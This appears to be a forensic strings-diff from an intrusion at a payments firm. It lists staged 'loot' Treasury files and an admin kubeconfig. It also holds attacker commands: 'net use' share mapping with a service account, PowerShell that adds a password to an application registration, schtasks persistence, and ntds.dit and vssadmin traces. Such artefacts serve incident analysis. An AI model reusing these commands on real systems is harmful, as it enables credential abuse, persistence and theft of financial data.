+      4 \Device\HarddiskVolume3\Temp\i267\loot\154__Treasury__Settlements__SETTLE-20261206-0815.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\153__Treasury__Settlements__SETTLE-20261206-0815.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\152__Treasury__Settlements__SETTLE-20261206-0715.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\151__Treasury__Settlements__SETTLE-20261206-0715.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\150__Treasury__Settlements__SETTLE-20261206-0615.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\149__Treasury__Settlements__SETTLE-20261206-0615.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\148__Treasury__Settlements__SETTLE-20261206-0515.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\147__Treasury__Settlements__SETTLE-20261206-0515.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\145__Treasury__Settlements__SETTLE-20261206-0415.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\144__Treasury__Settlements__SETTLE-20261206-0315.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\143__Treasury__Settlements__SETTLE-20261206-0315.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\142__Treasury__Settlements__SETTLE-20261206-0215.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\141__Treasury__Settlements__SETTLE-20261206-0215.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\140__Treasury__Settlements__SETTLE-20261206-0211.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\139__Treasury__Settlements__SETTLE-20261206-0211.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\138__Treasury__Settlements__SETTLE-20261205-2115.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\137__Treasury__Settlements__SETTLE-20261205-2115.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\136__Treasury__Settlements__SETTLE-20261205-2015.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\135__Treasury__Settlements__SETTLE-20261205-2015.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\134__Treasury__Settlements__SETTLE-20261205-1915.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\132__Treasury__Settlements__SETTLE-20261205-1815.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\130__Treasury__Settlements__SETTLE-20261205-1715.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\128__Treasury__Settlements__SETTLE-20261205-1707.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\127__Treasury__Settlements__SETTLE-20261205-1707.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\121__Treasury__Settlements__SETTLE-20261205-1315.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\120__Treasury__Settlements__SETTLE-20261205-1215.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\119__Treasury__Settlements__SETTLE-20261205-1215.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\118__Treasury__Settlements__SETTLE-20261205-1115.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\117__Treasury__Settlements__SETTLE-20261205-1115.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\116__Treasury__Settlements__SETTLE-20261205-1015.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\115__Treasury__Settlements__SETTLE-20261205-1015.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\114__Treasury__Settlements__SETTLE-20261205-0915.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\113__Treasury__Settlements__SETTLE-20261205-0915.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\112__Treasury__Settlements__SETTLE-20261205-0815.sig
+      4 \Device\HarddiskVolume3\Temp\i267\loot\111__Treasury__Settlements__SETTLE-20261205-0815.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\109__Treasury__Settlements__SETTLE-20261205-0715.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\108__Treasury__DecemberSettlements-2026__Settlements__Settlement_Batches_2026-12-04.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\107__Treasury__DecemberSettlements-2026__Exceptions__Settlement_Exception_Register.csv
+      4 \Device\HarddiskVolume3\Temp\i267\loot\106__Treasury__DecemberSettlements-2026__Exceptions__Settlement_Exceptions_Dec2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\105__Treasury__DecemberSettlements-2026__Exceptions__Exception_Review_Memo.docx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\103__Treasury__Safeguarding_Statement_Nov2026.pdf
+      4 \Device\HarddiskVolume3\Temp\i267\loot\102__Treasury__Safeguarding_Reconciliation_Dec2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\101__Treasury__Payout_Partner_Prefunding_Nov2026.xlsx
+      4 \Device\HarddiskVolume3\Temp\i267\loot\100__Treasury__Nostro_Reconciliation_Nov2026.xlsx
+      4 DecemberSettlements-2026\Exceptions\Settlement_Exceptions_Dec2026.xlsx
+      4 "C:\Windows\system32\net.exe" use 3: \\10.10.1.15\IT /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      4 "C:\Windows\system32\net.exe" use 2: \\10.10.1.15\HR /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      4 "C:\Windows\system32\net.exe" use 1: \\10.10.1.15\Finance /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      4 "C:\Windows\system32\net.exe" use \\10.10.1.15\Projects /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      4 C:\Users\adm.r.<REDACTED-B64>.tbres
+      4 C:\Users\adm.r.cruz\Links
+      4 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Templates
+      4 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\desktop.ini
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/System%20Tools/desktop.ini
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Startup/desktop.ini
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Administrative%20Tools/desktop.ini
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/Accessibility/desktop.ini
+      4 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\SendTo
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Recent/desktop.ini
+      4 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Recent\desktop.ini
+      4 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\desktop.ini
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/User%20Pinned/TaskBar/Microsoft%20Edge.lnk
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/User%20Pinned/TaskBar/File%20Explorer.lnk
+      4 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/desktop.ini
+      4 |\??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\Settings\settings.dat
+      4 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\AC\INetCache
+      4 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache\container.dat
+      4 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache\
+      4 C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\History
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_sr.db
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_96.db
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_2560.db
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_1920.db
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer\thumbcache_16.db
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Explorer
+      4 /C:/Users/adm.r.cruz/AppData/Local/Microsoft/Windows/Burn/Burn/desktop.ini
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Burn
+      4 C:\Users\adm.r.cruz\AppData\Local\Microsoft
+      4 C:\Users\adm.r.cruz\3D Objects
+      4 /C schtasks /Create /tn "Application Maintenance" /xml "{app}\t.xml
+      4 /c schtasks 
+      4 CreateInstanceEnumAsync: Win32_Processor
+      4 corp.mizanchain.comsvc_settleca01
+      4 CorpData\Treasury\Settle
+      4 CorpData\Treasury\Sett
+      4 CorpData\Treasury\Set
+      4 	CommandLine=  & net use "\\10.10.1.15\$s" /user:corp.mizanchain.com\svc_settle $PW 2>&1 | Out-String
+      4 <certutil.exe
+      4 C:\CorpData\Treasury\Settlements\SETTLE-202612
+      4 amd64_microsoft-windows-dsquery_31bf3856ad364e35_10.0.26100.7309_none_c9911d86ae4b7486
+      4 amd64_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.32698_en-us_bdccad8fdd28a115
+      4 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e
+      4 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0185e6a8db11a728\certutil.exe
+      4 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0185e6a8db11a728\certenc.dll
+      4 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10\certutil.exe
+      4 ain\??\C:\CorpData\Treasury
+      4 adm.r.cruzMIZAN
+      4 \adm.r.cruz\AppData\LocalLow
+      4 \adm.r.cruz\AppData\Local
+      4 \adm.r.cruz\App
+      4 \admin.kubeconfig|23
+      4 99__Treasury__Liquidity_Forecast_13wk_Dec2026.xlsx
+      4 98__Treasury__FX_Rates_Daily_Nov2026.xlsx
+      4 79__IT__Runbooks__k8s__admin.kubeconfig
+      4 188__Treasury__Settlements__settlement_batch_2026-11-27.csv
+      4 186__Treasury__Settlements__settlement_batch_2026-11-25.csv
+      4 171__Treasury__Settlements__SETTLE-20261206-1715.csv
+      4 166__Treasury__Settlements__SETTLE-20261206-1415.sig
+      4 165__Treasury__Settlements__SETTLE-20261206-1415.csv
+      4 153__Treasury__Settlements__SETTLE-20261206-0815.csv
+      4 148__Treasury__Settlements__SETTLE-20261206-0515.sig
+      4 145__Treasury__Settlements__SETTLE-20261206-0415.csv
+      4 144__Treasury__Settlements__SETTLE-20261206-0315.sig
+      4 140__Treasury__Settlements__SETTLE-20261206-0211.sig
+      4 137__Treasury__Settlements__SETTLE-20261205-2115.csvZ
+      4 136__Treasury__Settlements__SETTLE-20261205-2015.sigZ
+      4 123__Treasury__Settlements__SETTLE-20261205-1415.csv
+      4 122__Treasury__Settlements__SETTLE-20261205-1315.sig
+      4 121__Treasury__Settlements__SETTLE-20261205-1315.csv
+      4 120__Treasury__Settlements__SETTLE-20261205-1215.sig
+      4 119__Treasury__Settlements__SETTLE-20261205-1215.csv
+      4 117__Treasury__Settlements__SETTLE-20261205-1115.csv
+      4 115__Treasury__Settlements__SETTLE-20261205-1015.csv
+      4 114__Treasury__Settlements__SETTLE-20261205-0915.sig
+      4 113__Treasury__Settlements__SETTLE-20261205-0915.csv
+      4 112__Treasury__Settlements__SETTLE-20261205-0815.sig
+      4 111__Treasury__Settlements__SETTLE-20261205-0815.csv
+      4 110__Treasury__Settlements__SETTLE-20261205-0715.sig
+      4 108__Treasury__DecemberSettlements-2026__Settlements__Settlement_Batches_2026-12-04.csv
+      4 104__Treasury__Treasury_Committee_Minutes_Nov2026.docx
+      4 103__Treasury__Safeguarding_Statement_Nov2026.pdf
+      4 102__Treasury__Safeguarding_Reconciliation_Dec2026.xlsx
+      4 101__Treasury__Payout_Partner_Prefunding_Nov2026.xlsx
+      4 101.646708,22.482897,101.61735,22.339669,101.517782,22.259296,101.530021,22.194024,101.618134,21.959745,101.723277,21.850242,101.719931,21.773818,101.747827,21.611517,101.702101,21.259765,101.6962,21.221143,101.638458,21.222842,101.571102,21.26294,101.396143,21.252419,101.133595,21.84395,100.614201,21.615329,100.234183,21.570793,100.030377,22.123964,99.364219,22.175962,99.440049,22.395002,99.46631
+      4 100__Treasury__Nostro_Reconciliation_Nov2026.xlsx
+      4 01\\*\Treasury
+      4   $r2=Invoke-WebRequest -Method Post -Uri "$G/applications/5e40f32a-d206-4c88-a4de-12b4536a1056/addPassword" -Headers $h -Body $body -ContentType 'application/json' -TimeoutSec 45 -UseBasicParsing
+      4 $kc=Get-Content C:\CorpData\IT\Runbooks\k8s\admin.kubeconfig -Raw
+      4   $cred = New-Object System.Net.NetworkCredential('svc_settle','<REDACTED-SMB-PASSWORD>','corp.mizanchain.com')
+      3 y*\Treasury
+      3 x86_microsoft-windows-d..ommandline-ntdsutil_31bf3856ad364e35_10.0.26100.33822_none_cb335bb21eeaff44.manifest
+      3 x86_microsoft-windows-d..-ntdsutil.resources_31bf3856ad364e35_10.0.26100.32698_en-us_61ae120c24cb2fdf
+      3 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.33822_none_e09500a1916c30d7\schtasks.exe
+      3 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.1_none_9187ca465243b700\schtasks.exe
+      3 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c.manifest
+      3 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b\certutil.exe
+      3 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b\certenc.dll
+      3 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.7019_none_f35398eaf0b30ac2.manifest
+      3 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.7019_none_f35398eaf0b30ac2
+      3 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e.manifest
+      3 %windir%\system32\schtasks.exe /query /v /fo CSV
+      3 VSSADMIN.EXE-CEAFB416.pf
+      3 _volumec$\windows\ntds\ntds.dit
+      3 victim was not locked, you need lock firstschtasks //create //sc minute //mo 1 //tn cleansweepcheck //trmbr overwritten, successfully.
+      3 Users\adm.r.cruz\nt
+      3 \Users\adm.r.cruz\Desktop
+      3 \Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs
+      3 \Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu
